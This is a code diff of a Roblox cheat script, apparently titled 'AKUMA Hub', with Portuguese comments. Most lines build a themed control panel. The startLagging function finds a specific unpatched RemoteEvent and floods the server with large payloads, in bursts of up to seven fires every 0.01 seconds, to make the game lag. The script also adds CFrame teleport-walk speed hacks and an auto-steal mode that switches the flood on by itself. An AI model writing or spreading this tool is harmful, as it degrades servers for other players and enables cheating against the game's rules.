+		if btn then
+			recolorBtn(btn, (btn == guiBtn and guiOpen) and ACCENT or CTRL_BG)
+		end
+	end
+
+	-- Presets de power: strokes e estado
+	if powerPresetStrokes then
+		for _, st in pairs(powerPresetStrokes) do
+			if st then st.Color = ACCENT end
+		end
+	end
+
+	-- CFrame / Studs / Steal strokes
+	if cfV1Stroke then cfV1Stroke.Color = ACCENT end
+	if cfV2Stroke then cfV2Stroke.Color = ACCENT end
+	if stealStroke then stealStroke.Color = ACCENT end
+	for _, holder in ipairs({ versionBar, studsRow, stealTrack }) do
+		if holder then
+			local st = holder:FindFirstChildOfClass("UIStroke")
+			if st then st.Color = ACCENT end
+		end
+	end
+
+	-- Varredura geral: qualquer UIStroke restante sob o Main
+	for _, d in ipairs(Main:GetDescendants()) do
+		if d:IsA("UIStroke") then
+			-- nao pinta stroke dos swatches de tema (eles usam WHITE)
+			local parentBtn = d.Parent
+			local isSwatch = false
+			for _, info in ipairs(themeSwatches) do
+				if info.btn == parentBtn then isSwatch = true; break end
+			end
+			if not isSwatch and d ~= mainStroke then
+				d.Color = ACCENT
+			end
+		end
+	end
+	mainStroke.Color = AVATAR_RING
+
+	-- Preview shapes
+	for _, shape in ipairs({ previewExp, previewMini }) do
+		if shape then
+			shape.BackgroundColor3 = NAVY
+			local st = shape:FindFirstChildOfClass("UIStroke")
+			if st then st.Color = AVATAR_RING end
+			for _, ch in ipairs(shape:GetChildren()) do
+				if ch:IsA("Frame") and ch.Size.X.Scale > 0.5 then
+					ch.BackgroundColor3 = ACCENT
+				elseif ch:IsA("Frame") then
+					ch.BackgroundColor3 = SKY_TEXT
+				end
+			end
+		end
+	end
+
+	if paintPowerPresets then paintPowerPresets() end
+	if paintCFrame then paintCFrame() end
+	if paintSteal then paintSteal() end
+	if makeLockIcon then makeLockIcon(lockBtn, uiLocked) end
+	if updateKeybindButtons then updateKeybindButtons() end
+	guiBtn.BackgroundColor3 = guiOpen and ACCENT or CTRL_BG
+	paintThemeSwatches()
+	if not skipSave then saveConfig() end
+end
+
+-- Swatches de cor
+do
+	local n = #THEMES
+	local gap = 4
+	local size = math.floor((238 - gap * (n - 1)) / n)
+	for i, t in ipairs(THEMES) do
+		local b = Instance.new("TextButton")
+		b.Size = UDim2.fromOffset(size, 26)
+		b.Position = UDim2.fromOffset((i - 1) * (size + gap), 1)
+		b.BackgroundColor3 = t.accent
+		b.Text = ""
+		b.AutoButtonColor = false
+		b.Selectable = true
+		b.ZIndex = 4
+		b.Parent = colorRow
+		corner(b, 8)
+		local st = stroke(b, WHITE, 1, 0.5)
+		themeSwatches[i] = { id = t.id, btn = b, stroke = st }
+		b.MouseButton1Click:Connect(function()
+			applyTheme(t.id)
+		end)
+	end
+end
+
+local function openGui()
+	guiOpen = true
+	syncContent()
+	refreshGui()
+	applyLayout(true)
+end
+
+local function closeGui()
+	guiOpen = false
+	syncContent()
+	applyLayout(true)
+	saveConfig()
+end
+
+guiBtn.MouseButton1Click:Connect(function()
+	if guiOpen then closeGui() else openGui() end
+end)
+
+-- Packet Logic
+local function paintActivate()
+	if lagging then
+		StartBtn.Text = "DEACTIVATE"
+		startGradient.Color = startGradActive
+		startStroke.Color = HIGHLIGHT
+		mainStroke.Color = ACCENT_2
+	else
+		StartBtn.Text = "ACTIVATE"
+		startGradient.Color = startGradIdle
+		startStroke.Color = ACCENT
+		mainStroke.Color = AVATAR_RING
+	end
+	StartBtn.TextColor3 = WHITE
+end
+
+local function resolveEvent()
+	if Event and Event.Parent then return Event end
+	Event = nil
+	pcall(function()
+		local pkgs = RS:FindFirstChild("Packages")
+		local net = pkgs and pkgs:FindFirstChild("Net")
+		if not net then return end
+		local kids = net:GetChildren()
+		-- index 806: the unpatched remote from Unpatched_packet_f3; indices
+		-- 6/230 are the old patched ones this replaces, dropped entirely so
+		-- resolveEvent can't silently latch onto whatever now sits there.
+		for _, idx in ipairs({806}) do
+			local c = kids[idx]
+			if c and (c:IsA("RemoteEvent") or c:IsA("UnreliableRemoteEvent")) then
+				Event = c
+				return
+			end
+		end
+	end)
+	return Event
+end
+
+task.spawn(function()
+	for _ = 1, 20 do
+		if not ALIVE then return end
+		if resolveEvent() then return end
+		task.wait(0.5)
+	end
+end)
+
+local function getPayload(n)
+	if n ~= payloadSize then
+		payloadSize = n
+		payloadCache = table.create(n, function() end)
+	end
+	return payloadCache
 end
 
 local function startLagging()
 	if lagging then return end
+	if not resolveEvent() then
+		warn("[AKUMA] Remote de lag nao encontrado. Aguarde alguns segundos e tente de novo.")
+		return
+	end
 	lagging = true
-	Engine.customPower = config.Intensity
-	Engine.power = config.Intensity
-	Engine.custom = config.Delay
-	Engine.delay = config.Delay
-	Engine.cache = nil
-	Engine.start()
-	paintRunning()
+	paintActivate()
+
+	lagThread = task.spawn(function()
+		while lagging and ALIVE do
+			if not resolveEvent() then
+				task.wait(0.5)
+			else
+				-- le o power a cada ciclo: mudancas e troca de versao valem na hora
+				local payload = getPayload(clampPower(getCurrentPower(), selectedVersion))
+				if selectedVersion == 3 then
+					-- Method 3 = Zezin Packet Lagger (burst ~7 fires / 0.01s)
+					for _ = 1, 7 do
+						pcall(function() Event:FireServer(payload) end)
+					end
+					task.wait(0.01)
+				else
+					-- Method 1 / Method 2 (YOUT) = single fire
+					pcall(function() Event:FireServer(payload) end)
+					task.wait(0.05)
+				end
+			end
+		end
+	end)
 end
+
 local function stopLagging()
 	if not lagging then return end
 	lagging = false
-	Engine.stop()
-	paintIdle()
+	if lagThread then
+		pcall(task.cancel, lagThread)
+		lagThread = nil
+	end
+	paintActivate()
 end
-startBtn.MouseButton1Click:Connect(function()
-	if lagging then stopLagging() else startLagging() end
-end)
-miniStartBtn.MouseButton1Click:Connect(function()
-	if lagging then stopLagging() else startLagging() end
-end)
-UserInputService.InputBegan:Connect(function(input, gp)
-	if listening then return end
-	local isPad = input.UserInputType.Name:match("^Gamepad%d") ~= nil
-	if isPad then
-		if isGamepadKey(config.Keybind) and input.KeyCode.Name == config.Keybind then
-			if lagging then stopLagging() else startLagging() end
+
+local function flipLag(state)
+	if state then startLagging() else stopLagging() end
+end
+
+-- Auto Steal
+RunService.Heartbeat:Connect(function()
+	if not ALIVE then return end
+	if not cfg.autoBrainrot then
+		brainrotMode = false
+		lastBrainrotState = false
+		autoStarted = false
+		return
+	end
+	local char = plr.Character
+	if not char then return end
+	local hum = char:FindFirstChildOfClass("Humanoid")
+	if not hum then return end
+	local hasBrainrot = hum.WalkSpeed < 25
+	if hasBrainrot and not lastBrainrotState then
+		lastBrainrotState = true
+		brainrotMode = true
+		if not lagging then
+			autoStarted = true
+			startLagging()
 		end
-	elseif not gp and input.UserInputType == Enum.UserInputType.Keyboard and input.KeyCode.Name == config.Keybind then
+	elseif not hasBrainrot and lastBrainrotState then
+		lastBrainrotState = false
+		brainrotMode = false
+		if autoStarted and lagging then
+			stopLagging()
+		end
+		autoStarted = false
+	end
+end)
+
+-- CFrame
+task.spawn(function()
+	while gui.Parent do
+		if cframeSel == "v1" and lagging then
+			local char = LP.Character
+			local hrp = char and char:FindFirstChild("HumanoidRootPart")
+			local hum = char and char:FindFirstChildOfClass("Humanoid")
+			if hrp and hum and hum.Health > 0 and hum.MoveDirection.Magnitude > 0.05 then
+				local moveDir = hum.MoveDirection.Unit
+				hrp.CFrame = hrp.CFrame + (moveDir * 6)
+			end
+			task.wait(0.1)
+		else
+			task.wait(0.05)
+		end
+	end
+end)
+
+-- CFrame V2 (Violette walk)
+local cframeV2Conn = nil
+local lastV2Walk = 0
+local function startV2Walk()
+	if cframeV2Conn then return end
+	cframeV2Conn = RunService.RenderStepped:Connect(function()
+		local char = LP.Character
+		if not char then return end
+		local hum = char:FindFirstChildOfClass("Humanoid")
+		local hrp = char:FindFirstChild("HumanoidRootPart")
+		if not hum or not hrp then return end
+		local mv = hum.MoveDirection
+		if mv.Magnitude > 0 then
+			local now = tick()
+			if now - lastV2Walk >= V2_DELAY then
+				lastV2Walk = now
+				hrp.CFrame = hrp.CFrame + (mv * V2_STUDS)
+			end
+		end
+	end)
+end
+local function stopV2Walk()
+	if cframeV2Conn then cframeV2Conn:Disconnect(); cframeV2Conn = nil end
+end
+task.spawn(function()
+	while gui.Parent do
+		if cframeSel == "v2" and lagging then startV2Walk() else stopV2Walk() end
+		task.wait(0.05)
+	end
+end)
+
+-- Config
+function saveConfig()
+	pcall(function()
+		if writefile then
+			writefile(CONFIG_FILE, HttpService:JSONEncode({
+				ActiveOnSteal = cfg.autoBrainrot,
+				CFrameEnabled = cframeSel ~= "off",
+				CFrameSel = cframeSel,
+				CFrameLast = cframeLast,
+				IOSPower = iosPower,
+				AndroidPower = androidPower,
+				YoutPower = youtPower,
+				Version = selectedVersion,
+				Studs = V2_STUDS,
+				MainPosition = {
+					XScale = Main.Position.X.Scale,
+					XOffset = Main.Position.X.Offset,
+					YScale = Main.Position.Y.Scale,
+					YOffset = Main.Position.Y.Offset
+				},
+				Collapsed = isCollapsed,
+				Locked = uiLocked,
+				GuiSize = guiScale,
+				MiniSize = miniScale,
+				ToggleLagKey = keybinds.toggleLag.Name,
+				Theme = currentTheme,
+			}))
+		end
+	end)
+end
+
+local function loadConfig()
+	if not (readfile and isfile and isfile(CONFIG_FILE)) then return end
+	local ok, saved = pcall(function() return HttpService:JSONDecode(readfile(CONFIG_FILE)) end)
+	if not (ok and type(saved) == "table") then return end
+
+	if type(saved.MainPosition) == "table" then
+		local p = saved.MainPosition
+		Main.Position = UDim2.new(p.XScale or 0.5, p.XOffset or -W/2, p.YScale or 0.5, p.YOffset or -H/2)
+	end
+	if type(saved.ActiveOnSteal) == "boolean" then
+		cfg.autoBrainrot = saved.ActiveOnSteal
+	end
+	if type(saved.CFrameSel) == "string" and (saved.CFrameSel == "off" or saved.CFrameSel == "v1" or saved.CFrameSel == "v2") then
+		cframeSel = saved.CFrameSel
+	elseif type(saved.CFrameEnabled) == "boolean" then
+		cframeSel = saved.CFrameEnabled and "v1" or "off"
+	end
+	if saved.CFrameLast == "v1" or saved.CFrameLast == "v2" then cframeLast = saved.CFrameLast end
+	if type(saved.IOSPower) == "number" then
+		iosPower = clampPower(saved.IOSPower, 1)
+	end
+	if type(saved.AndroidPower) == "number" then
+		androidPower = clampPower(saved.AndroidPower, 2)
+	end
+	if type(saved.YoutPower) == "number" then
+		youtPower = clampPower(saved.YoutPower, 3)
+	end
+	if type(saved.Version) == "number" and (saved.Version == 1 or saved.Version == 2 or saved.Version == 3) then
+		-- migrate: old 2=Zezin→Method3, old 3=YOUT→Method2
+		if saved.Version == 2 then
+			selectedVersion = 3
+		elseif saved.Version == 3 then
+			selectedVersion = 2
+		else
+			selectedVersion = 1
+		end
+	end
+	if type(saved.Studs) == "number" then
+		V2_STUDS = math.clamp(math.floor(saved.Studs), STUDS_MIN, STUDS_MAX)
+	end
+	if type(saved.Locked) == "boolean" then
+		uiLocked = saved.Locked
+		makeLockIcon(lockBtn, uiLocked)
+	end
+	if type(saved.GuiSize) == "number" then
+		guiScale = clampScale(saved.GuiSize, GUI_MIN, GUI_MAX)
+	end
+	if type(saved.MiniSize) == "number" then
+		miniScale = clampScale(saved.MiniSize, MINI_MIN, MINI_MAX)
+	end
+	if type(saved.ToggleLagKey) == "string" then
+		local k = Enum.KeyCode[saved.ToggleLagKey]
+		if k then keybinds.toggleLag = k end
+	end
+	if type(saved.Collapsed) == "boolean" then
+		isCollapsed = saved.Collapsed
+	end
+	if type(saved.Theme) == "string" then
+		currentTheme = saved.Theme
+	end
+end
+
+-- Connections
+StartBtn.MouseButton1Click:Connect(function()
+	autoStarted = false
+	if lagging then stopLagging() else startLagging() end
+end)
+
+cfV1Btn.MouseButton1Click:Connect(function()
+	setCFrame(cframeSel == "v1" and "off" or "v1")
+end)
+cfV2Btn.MouseButton1Click:Connect(function()
+	setCFrame(cframeSel == "v2" and "off" or "v2")
+end)
+
+stealTrack.MouseButton1Click:Connect(function()
+	cfg.autoBrainrot = not cfg.autoBrainrot
+	paintSteal()
+	saveConfig()
+end)
+
+lockBtn.MouseButton1Click:Connect(function()
+	uiLocked = not uiLocked
+	makeLockIcon(lockBtn, uiLocked)
+	saveConfig()
+end)
+
+minBtn.MouseButton1Click:Connect(function()
+	if guiOpen then
+		closeGui()
+		return
+	end
+	isCollapsed = not isCollapsed
+	syncContent()
+	applyLayout(true)
+	saveConfig()
+end)
+
+UIS.InputBegan:Connect(function(input, gpe)
+	if not ALIVE then return end
+	if rebinding then
+		local isKey = input.UserInputType == Enum.UserInputType.Keyboard
+		local isPad = input.UserInputType.Name:sub(1, 7) == "Gamepad"
+		if isKey then
+			if UIS:GetFocusedTextBox() then return end
+			if input.KeyCode == Enum.KeyCode.Escape then
+				cancelRebind()
+			else
+				applyRebind(rebinding, input.KeyCode)
+			end
+		elseif isPad and rebinding == "toggleLag" and input.KeyCode ~= Enum.KeyCode.Unknown and not input.KeyCode.Name:find("Thumbstick") then
+			if input.KeyCode == Enum.KeyCode.ButtonB then
+				cancelRebind() -- B cancela no controle
+			else
+				applyRebind(rebinding, input.KeyCode)
+			end
+		end
+		return
+	end
+
+	if gpe then return end
+
+	if input.KeyCode == keybinds.toggleLag then
+		autoStarted = false
 		if lagging then stopLagging() else startLagging() end
 	end
 end)
 
--- MINIMIZE / EXPAND
-local function applyMinimized()
-	if config.Minimized then
-		main.Size = UDim2.fromOffset(GUI_W, MINI_H)
-		expanded.Visible = false
-		miniBar.Visible = true
-		minBtn.Text = "+"
-	else
-		main.Size = UDim2.fromOffset(GUI_W, GUI_H)
-		expanded.Visible = true
-		miniBar.Visible = false
-		minBtn.Text = "-"
-	end
+-- Drag
+local function makeDrag(handle, target)
+	local dragging, dragStart, startPos
+	handle.InputBegan:Connect(function(input)
+		if uiLocked then return end
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			dragging = true
+			dragStart = input.Position
+			startPos = target.Position
+		end
+	end)
+	UIS.InputChanged:Connect(function(input)
+		if not dragging then return end
+		if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+			local d = input.Position - dragStart
+			target.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+		end
+	end)
+	UIS.InputEnded:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			if dragging then
+				dragging = false
+				saveConfig()
+			end
+		end
+	end)
 end
-minBtn.MouseButton1Click:Connect(function()
-	config.Minimized = not config.Minimized
-	applyMinimized(); saveConfig()
-end)
+makeDrag(header, Main)
 
--- DRAG
-local dragging, dragStart, startPos, touchIndex = false
-local function clampPos(pos)
-	local cam = workspace.CurrentCamera
-	local vs = cam and cam.ViewportSize or Vector2.new(1920, 1080)
-	local inset = GuiService:GetGuiInset()
-	local x = math.clamp(pos.X.Offset + pos.X.Scale * vs.X, 0, math.max(0, vs.X - main.AbsoluteSize.X))
-	local y = math.clamp(pos.Y.Offset + pos.Y.Scale * (vs.Y - inset.Y), 0, math.max(0, vs.Y - inset.Y - main.AbsoluteSize.Y))
-	return UDim2.fromOffset(x, y)
+gui.Destroying:Connect(function() saveConfig(); ALIVE = false; lagging = false; stopV2Walk() end)
+
+-- Kill-switch para a proxima execucao
+ENV.AKUMAStop = function()
+	ALIVE = false
+	lagging = false
+	if lagThread then pcall(task.cancel, lagThread); lagThread = nil end
+	stopV2Walk()
+	pcall(function() gui:Destroy() end)
 end
-main.InputBegan:Connect(function(input)
-	if config.MainLocked then return end
-	if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-		dragging = true
-		dragStart = input.Position
-		startPos = main.Position
-		touchIndex = input.UserInputType == Enum.UserInputType.Touch and input.UserInputIndex or nil
-	end
-end)
-UserInputService.InputChanged:Connect(function(input)
-	if not dragging then return end
-	local isTouch = input.UserInputType == Enum.UserInputType.Touch
-	if isTouch or input.UserInputType == Enum.UserInputType.MouseMovement then
-		if isTouch and touchIndex and input.UserInputIndex ~= touchIndex then return end
-		local delta = input.Position - dragStart
-		main.Position = clampPos(UDim2.new(
-			startPos.X.Scale, startPos.X.Offset + delta.X,
-			startPos.Y.Scale, startPos.Y.Offset + delta.Y
-		))
-	end
-end)
-UserInputService.InputEnded:Connect(function(input)
-	if not dragging then return end
-	local isTouch = input.UserInputType == Enum.UserInputType.Touch
-	if isTouch or input.UserInputType == Enum.UserInputType.MouseButton1 then
-		if isTouch and touchIndex and input.UserInputIndex ~= touchIndex then return end
-		dragging = false
-		touchIndex = nil
-		config.MainX = main.Position.X.Offset
-		config.MainY = main.Position.Y.Offset
-		saveConfig()
-	end
-end)
 
--- INIT
-applyMinimized()
-paintIdle()
-applyAccent(config.ThemeName)
-paintStreamer()
-refreshStreamerMasks()
-print("[VIOLETTE RELAY LAGGER] loaded with real RELAY engine")
+-- Inicializacao
+loadConfig()
+paintActivate()
+paintSteal()
+paintCFrame()
+paintVersion()
+paintStuds()
+applyTheme(currentTheme, true)
+updateKeybindButtons()
+refreshGui()
+syncContent()
+applyLayout(false)
+
+print("AKUMA Hub — Method 1/2/3 | Studs | Cores GUI | +/-1K")
